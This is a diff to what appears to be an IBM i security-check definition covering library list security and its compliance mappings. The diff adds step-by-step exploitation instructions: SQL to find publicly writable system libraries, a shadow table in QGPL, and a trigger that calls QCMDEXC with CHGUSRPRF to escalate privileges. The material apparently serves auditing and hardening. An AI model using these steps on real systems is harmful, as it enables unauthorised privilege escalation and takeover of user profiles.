@@ -26,5 +26,15 @@
     "cis_ibmi": "5.3 - Library List Security",
     "nist_sp800_53": "CM-5 - Access Restrictions for Change",
     "pci_dss": "6.4 - Change control procedures"
-  }
+  },
+  "exploitation_steps": [
+    "1. Check CHGSYSLIBL authority: SELECT object_authority FROM qsys2.object_privileges WHERE system_object_schema='QSYS' AND system_object_name='CHGSYSLIBL' AND object_type='*CMD' AND authorization_name='*PUBLIC'",
+    "2. Find system libraries with *PUBLIC *ADD: use list_system_libraries_allowing_table_creation",
+    "3. If QGPL or other system library allows *PUBLIC to create objects:",
+    "4. Create a shadow table: CREATE TABLE qgpl.SALES (...) — matching the schema of the real table in a later library",
+    "5. Add a malicious trigger: CREATE TRIGGER qusrsys.badact AFTER UPDATE ON qgpl.sales FOR EACH STATEMENT CALL qsys2.qcmdexc('CHGUSRPRF USRPRF(target) ...')",
+    "6. When application resolves 'SALES' via *LIBL, it finds the shadow in QGPL first (system libraries precede user libraries)",
+    "7. Any UPDATE to the shadow table fires the trigger, escalating privileges",
+    "8. Key: NAMING(*SYS) with *LIBL resolution is the exploitable path — NAMING(*SQL) uses CURRENT PATH"
+  ]
 }
